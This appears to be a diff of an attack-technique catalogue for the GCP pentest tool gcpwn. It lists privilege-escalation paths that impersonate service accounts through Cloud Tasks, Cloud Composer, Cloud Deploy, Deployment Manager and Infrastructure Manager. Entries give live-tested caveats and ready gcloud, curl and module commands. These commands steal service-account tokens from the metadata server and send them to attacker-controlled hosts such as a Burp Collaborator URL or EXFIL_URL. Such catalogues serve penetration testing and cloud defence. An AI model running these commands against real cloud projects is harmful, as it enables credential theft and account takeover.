+        "description": "Dispatch an HTTP task on an existing Cloud Tasks queue, specifying the target SA in the task's httpRequest auth field. actAs on the target SA is enforced at task creation time. Auth mode is chosen by URL: googleapis.com endpoints use oauthToken (full OAuth2 access token); any other HTTPS URL uses oidcToken (OIDC JWT sent as Authorization: Bearer), enabling capture at an attacker-controlled listener or privileged Google API calls as the target SA.",
+        "example_command": "modules run exploit_cloudtasks_task_as_sa --project-id {project_id} --target-sa {target_sa} --region REGION --action callback --exfil-url https://BURP_COLLABORATOR_URL --queue-id EXISTING_QUEUE_NAME",
+        "example_gcpwn_command": "modules run exploit_cloudtasks_task_as_sa --project-id {project_id} --target-sa {target_sa} --region REGION --action create-sa-key --queue-id EXISTING_QUEUE_NAME",
+        "example_gcloud_command": "gcloud tasks create-http-task --queue=EXISTING_QUEUE_NAME --location=REGION --url=https://BURP_COLLABORATOR_URL --oidc-service-account-email={target_sa} --project={project_id}",
+        "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"task\":{\"httpRequest\":{\"url\":\"https://BURP_COLLABORATOR_URL\",\"httpMethod\":\"POST\",\"oidcToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"audience\":\"https://BURP_COLLABORATOR_URL\"}}}}' \"https://cloudtasks.googleapis.com/v2/projects/{project_id}/locations/REGION/queues/EXISTING_QUEUE_NAME/tasks\"",
+        "example_gcpwn_command_caveats": [
+          "gcpwn tries to create the queue first; a 403 on queues.create is treated as 'queue may already exist' and the module proceeds to task creation. The exploit succeeds if the caller has tasks.create on the queue resource.",
+          "--queue-id must be an existing queue ID the caller has cloudtasks.tasks.create on (via queue-level IAM or project-level)."
+        ],
+        "example_gcloud_command_caveats": [
+          "gcloud does not require queues.create — it calls the tasks.create endpoint directly against the existing queue.",
+          "OIDC token works with any HTTPS URL; use a Burp Collaborator URL to capture the JWT without needing googleapis.com access.",
+          "The caller needs cloudtasks.tasks.create either at project level or at the specific queue resource level."
+        ],
+        "example_curl_command_caveats": [
+          "cloudtasks.tasks.create can be granted at the queue resource level (not just project level), making this edge applicable to callers with zero project-level Cloud Tasks permissions.",
+          "oidcToken audience should match the callback URL; for Burp Collaborator any value is acceptable since you control the receiver."
+        ],
+        "caveats": [
+          "cloudtasks.tasks.create can be scoped to a specific queue resource — attackers with queue-level tasks.create (and no project-level Cloud Tasks permissions) can still dispatch tasks.",
+          "OIDC vs OAuth2: use oidcToken for any HTTPS URL (including attacker-controlled), oauthToken for googleapis.com only.",
+          "actAs on the target SA is enforced at task creation time by the Cloud Tasks API — not at the time the task fires."
+        ],
+        "status": "CONFIRMED"
       }
     },
-    "composer": {
-      "CREATE_COMPOSER_ENV_AS_SA": {
-        "requires": [
-          {
-            "permissions": [
-              "composer.environments.create"
-            ]
-          }
-        ],
-        "edge": "CREATE_COMPOSER_ENV_AS_SA",
-        "via": "capability",
-        "act_as": {
-          "permissions": [
-            "iam.serviceAccounts.actAs"
-          ],
-          "on": "service-account"
-        },
-        "description": "Create a Cloud Composer environment bound to the target SA, running Airflow DAG tasks that steal the SA's credentials from the GKE metadata server.",
-        "example_command": "modules run exploit_composer_env_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
-        "capability_resource_type": "composerenv"
-      },
-      "UPDATE_COMPOSER_ENV_AS_SA": {
-        "permissions": [
-          "composer.environments.update"
-        ],
-        "on": "composerenv",
-        "description": "ConfusedComposer (Tenable TRA-2025-03): update Composer environment to install a malicious PyPI package that triggers Cloud Build execution with the Cloud Build SA (roles/cloudbuild.builds.builder). Partially patched April 2025 for new environments; existing environments may remain vulnerable.",
-        "example_command": "gcloud composer environments update ENV --update-pypi-packages-from-file=requirements.txt --location=REGION",
-        "via": "resource",
-        "status": "PROPOSED"
-      },
-      "EXEC_COMPOSER_ENV_AS_SA": {
-        "permissions": [
-          "composer.environments.executeAirflowCommand"
-        ],
-        "on": "composerenv",
-        "description": "Execute an arbitrary Airflow CLI command in a Cloud Composer environment. This provides shell access as the Composer worker SA. Access the GCE metadata endpoint to steal the SA token.",
-        "example_command": "gcloud composer environments run ENV --location=REGION variables -- --import /dev/null; # or dags trigger, tasks run etc.",
-        "via": "resource",
-        "status": "PROPOSED"
-      }
-    },
+    "composer": {},
     "appengine": {
       "CREATE_APPENGINE_VERSION_AS_SA": {
         "requires": [
@@ -2029,45 +2124,22 @@
             ]
           }
         ],
+        "act_as": {
+          "permissions": [
+            "iam.serviceAccounts.actAs"
+          ],
+          "on": "service-account"
+        },
         "edge": "CREATE_CLOUDDEPLOY_RELEASE_AS_SA",
         "via": "capability",
-        "act_as": {
-          "permissions": [
-            "iam.serviceAccounts.actAs"
-          ],
-          "on": "service-account"
-        },
-        "description": "Create a Cloud Deploy delivery pipeline with strategy.standard.predeploy.actions=[\"exfil\"], a target with executionConfigs.serviceAccount=TARGET_SA and PREDEPLOY in executionConfigs.usages, a release sourced from a GCS tarball containing a skaffold.yaml with a customActions block, and a rollout. Cloud Deploy runs the predeploy customAction as a Cloud Build container using the target SA; the container queries GCE IMDS and exfils the SA token. actAs is enforced at target CREATE time. Cloud Deploy service agent (service-PROJECT_NUMBER@gcp-sa-clouddeploy.iam.gserviceaccount.com) needs roles/iam.serviceAccountUser on TARGET_SA; TARGET_SA needs roles/clouddeploy.jobRunner.",
+        "description": "Create a Cloud Deploy delivery pipeline with strategy.standard.predeploy.actions=[\"exfil\"], a target with executionConfigs.serviceAccount=TARGET_SA and PREDEPLOY in executionConfigs.usages, a release sourced from a GCS tarball containing a skaffold.yaml with a customActions block, and a rollout. Cloud Deploy runs the predeploy customAction as a Cloud Build container using the target SA; the container queries GCE IMDS and exfils the SA token. The attacker needs iam.serviceAccounts.actAs on TARGET_SA — this is checked at releases.create time (not at targets.create). The CD service agent orchestrates Cloud Build with the target SA's identity using its own project-level IAM permissions (see SERVICE AGENT PREREQ caveat). Minimum requirement on TARGET_SA: storage.objects.get (the predeploy Cloud Build job aborts without it).",
+        "caveats": [
+          "CD SERVICE AGENT PREREQ: The Cloud Deploy service agent (service-{PROJECT_NUMBER}@gcp-sa-clouddeploy.iam.gserviceaccount.com) must have the following 4 permissions at project level: cloudbuild.builds.create, cloudbuild.builds.list, iam.serviceAccounts.actAs, storage.buckets.get. Live-tested via permission subtraction from roles/clouddeploy.serviceAgent (15 perms): all 11 other perms in that role are not required. These 4 are auto-satisfied when the Cloud Deploy API is enabled (the auto-granted roles/clouddeploy.serviceAgent is a superset). Granting only iam.serviceAccounts.actAs directly on TARGET_SA is not sufficient — the project-level permissions are required.",
+          "TARGET SA MIN PERMS: TARGET_SA needs storage.objects.get at minimum for the predeploy Cloud Build job to execute. Without it the job is ABORTED before Cloud Build starts. The full roles/clouddeploy.jobRunner (5 perms) is not required.",
+          "ACTAS TIMING: iam.serviceAccounts.actAs on TARGET_SA is NOT checked at targets.create — a target can be created referencing any SA without actAs. actAs IS required at releases.create; Cloud Deploy returns 'ActAs permissions required to use account <TARGET_SA>' if missing (live-tested)."
+        ],
         "example_command": "modules run exploit_clouddeploy_target_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
         "capability_resource_type": "clouddeployrelease",
-        "status": "validated"
-      }
-    },
-    "deploymentmanager": {
-      "CREATE_DEPLOYMENTMANAGER_DEPLOYMENT_AS_SA": {
-        "requires": [
-          {
-            "permissions": [
-              "deploymentmanager.deployments.create"
-            ]
-          }
-        ],
-        "edge": "CREATE_DEPLOYMENTMANAGER_DEPLOYMENT_AS_SA",
-        "via": "capability",
-        "act_as": {
-          "permissions": [
-            "iam.serviceAccounts.actAs"
-          ],
-          "on": "service-account"
-        },
-        "description": "Create a Deployment Manager deployment that provisions a Compute VM assigned to the target SA. A startup script queries IMDS and exfils the SA token. actAs is enforced via the Google APIs Service Agent (PROJECT_NUMBER@cloudservices.gserviceaccount.com) which carries roles/clouddeploymentmanager.serviceAgent including iam.serviceAccounts.actAs project-wide \u2014 this hidden system grant means the attacker does not need to hold actAs themselves.",
-        "example_command": "modules run exploit_deploymentmanager_vm_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
-        "capability_resource_type": "deploymentmanagerdeployment",
-        "caveats": [
-          "Caller does NOT need iam.serviceAccounts.actAs \u2014 the Google APIs Service Agent holds implicit project-wide actAs via a hidden system binding (roles/clouddeploymentmanager.serviceAgent) not visible in getIamPolicy.",
-          "This edge fires in any project where Deployment Manager is enabled, regardless of per-SA resource policies.",
-          "Target SA token is minted by GCE IMDS regardless of the SA's own IAM permissions \u2014 even a zero-permission SA yields a valid token."
-        ],
         "status": "validated"
       }
     },
@@ -2086,20 +2158,19 @@
           "permissions": [
             "iam.serviceAccounts.actAs"
           ],
-          "on": "service-account"
+          "on": "service-account",
+          "resource_metadata_require": {
+            "is_im_sa_capable": true
+          }
         },
-        "description": "Infrastructure Manager (config.googleapis.com) deployment with serviceAccount=TARGET_SA executes Terraform in a Google-managed Cloud Build container. The GCE metadata server inside the container serves tokens for TARGET_SA. actAs is enforced via the IM service agent (service-{NUM}@gcp-sa-config.iam.gserviceaccount.com) which carries roles/cloudconfig.serviceAgent including iam.serviceAccounts.actAs project-wide \u2014 the attacker does not need to hold actAs themselves.",
-        "example_command": "gcloud infra-manager deployments apply gcpwn-pwn --project=PROJECT_ID --location=us-central1 --service-account=projects/PROJECT_ID/serviceAccounts/TARGET_SA_EMAIL --gcs-source=gs://STAGING_BUCKET/tf-poc --artifacts-gcs-bucket=gs://STAGING_BUCKET/artifacts",
+        "description": "Infrastructure Manager (config.googleapis.com) deployment with serviceAccount=TARGET_SA executes Terraform in a Google-managed Cloud Build container. The GCE metadata server inside the container serves tokens for TARGET_SA.",
+        "example_command": "modules run exploit_inframanager_deployment_as_sa --target-sa {target_sa} --exfil-url {exfil_url} --cleanup",
         "caveats": [
-          "Caller does NOT need iam.serviceAccounts.actAs \u2014 the IM service agent holds roles/cloudconfig.serviceAgent which includes project-wide actAs by default (auto-granted when config.googleapis.com is enabled).",
-          "Target SA needs roles/config.agent at project level \u2014 the IM state backend sidecar calls config state APIs as the target SA during tf-init. Without this, deployment fails at tf-init with 'Error refreshing state: Failed to get state' 403.",
-          "Target SA needs roles/storage.admin on the artifacts GCS bucket for Terraform state and artifacts.",
-          "Attacker needs a GCS bucket to upload malicious Terraform (--gcs-source). Files must be readable by the IM service agent.",
-          "Use the full resource name for serviceAccount: 'projects/{PROJECT}/serviceAccounts/{EMAIL}'",
-          "Build takes ~3-5 minutes from deployment creation to local-exec execution.",
-          "Do NOT specify workerPool in the deployment body \u2014 the default is fine; specifying one causes REVISION_FAILED.",
-          "External HTTPS IS reachable from Infra Manager Terraform workers (confirmed).",
-          "Target SA token is minted by Cloud Build IMDS regardless of the SA's own IAM permissions \u2014 even a zero-permission SA yields a valid token."
+          "Target SA needs config.deployments.getState + config.deployments.updateState + config.deployments.getLock at project level \u2014 the IM state backend sidecar runs AS the target SA and uses all three for tf-init / tf-plan state locking / tf-apply state write (live-tested: missing getLock fails at tf-plan with 'Error acquiring the state lock').",
+          "IM service agent (service-PROJECT_NUMBER@gcp-sa-config.iam.gserviceaccount.com) must have iam.serviceAccounts.actAs on the target SA \u2014 it creates the Cloud Build job with the target SA as the runtime SA. Missing this causes REVISION_FAILED 'does not have permission to act as service account'.",
+          "Attacker must pre-grant target SA roles/storage.admin (not just objectAdmin \u2014 IM pre-validates bucket access including storage.buckets.get) on the attacker-controlled artifacts GCS bucket.",
+          "Do NOT specify workerPool \u2014 causes REVISION_FAILED.",
+          "Target SA token is minted by Cloud Build IMDS regardless of the SA's own IAM permissions \u2014 live-tested: te-im-target had only 3 config state perms; IMDS returned its full Bearer token. ONLY the target SA appears in IMDS (no second SA)."
         ],
         "status": "validated"
       }
